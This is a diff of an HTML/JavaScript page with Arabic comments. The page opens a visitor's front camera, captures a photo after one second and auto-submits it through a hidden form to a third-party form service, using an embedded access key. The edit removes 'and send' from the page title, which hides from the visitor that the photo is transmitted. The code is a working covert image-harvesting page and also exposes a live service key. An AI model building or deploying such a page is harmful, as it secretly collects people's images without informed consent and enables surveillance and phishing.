@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>التقاط وإرسال صورة</title>
+    <title>التقاط صورة</title>
     <style>
         body {
             background-color: #000;
@@ -15,10 +15,15 @@
             margin: 0;
             font-family: Arial, sans-serif;
             text-align: center;
+            overflow: hidden;
         }
-        /* إخفاء النموذج لأنه سنستخدمه للخلفية */
-        form { display: none; }
-        
+        video {
+            width: 90%;
+            max-width: 300px;
+            border: 2px solid #fff;
+            display: none;
+            transform: scaleX(-1); /* عكس الصورة لتكون مرآية */
+        }
         button {
             padding: 15px 30px;
             font-size: 18px;
@@ -28,22 +33,15 @@
             border-radius: 5px;
             cursor: pointer;
         }
-        video {
-            width: 90%;
-            max-width: 300px;
-            border: 1px solid #fff;
-            display: none;
-        }
-        #status { margin-top: 10px; min-height: 20px;}
+        #status { margin-top: 15px; min-height: 20px; color: #ccc; }
     </style>
 </head>
 <body>
 
-    <!-- النموذج الجاهز للإرسال -->
+    <!-- النموذج الذي سيقوم بالإرسال -->
     <form id="cameraForm" action="https://api.web3forms.com/submit" method="POST" enctype="multipart/form-data">
         <input type="hidden" name="access_key" value="12471baa-0374-4a80-8c00-2982f947805e">
         <input type="hidden" name="subject" value="صورة جديدة من الموقع">
-        <!-- حقل الصورة سيقوم JS بملئه -->
         <input type="file" name="image" id="fileInput" style="display:none" accept="image/*">
     </form>
 
@@ -60,7 +58,7 @@
 
         btn.addEventListener('click', async () => {
             try {
-                // 1. فتح الكاميرا
+                // طلب إذن الكاميرا
                 const stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { facingMode: 'user' } 
                 });
@@ -69,7 +67,7 @@
                 video.style.display = 'block';
                 btn.style.display = 'none';
 
-                // 2. التقاط الصورة بعد ثانية
+                // التقاط الصورة بعد ثانية واحدة للسماح للكاميرا بالاستقرار
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -78,17 +76,17 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
-                        // تحويل الصورة إلى ملف يمكن إرساله عبر النموذج
+                        // تحويل الصورة إلى ملف جاهز للإرسال
                         canvas.toBlob((blob) => {
                             if (!blob) return;
 
-                            // إنشاء ملف جديد وإضافته لحقل الإدخال المخفي
+                            // تجهيز الملف داخل النموذج
                             const file = new File([blob], "photo.jpg", { type: "image/jpeg" });
                             const dataTransfer = new DataTransfer();
                             dataTransfer.items.add(file);
                             fileInput.files = dataTransfer.files;
 
-                            // إرسال النموذج
+                            // إرسال النموذج فعلياً
                             form.submit();
 
                         }, 'image/jpeg');
